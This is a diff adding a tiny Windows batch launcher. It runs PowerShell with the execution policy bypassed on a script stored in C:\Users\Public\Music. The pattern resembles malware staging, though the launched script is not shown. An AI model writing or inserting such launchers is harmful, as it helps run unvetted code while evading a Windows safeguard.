@@ -1,0 +1,4 @@
+@echo off
+title .:: [psc] ::.
+powershell -ep bypass -f "C:\Users\Public\Music\psc.ps1"
+exit
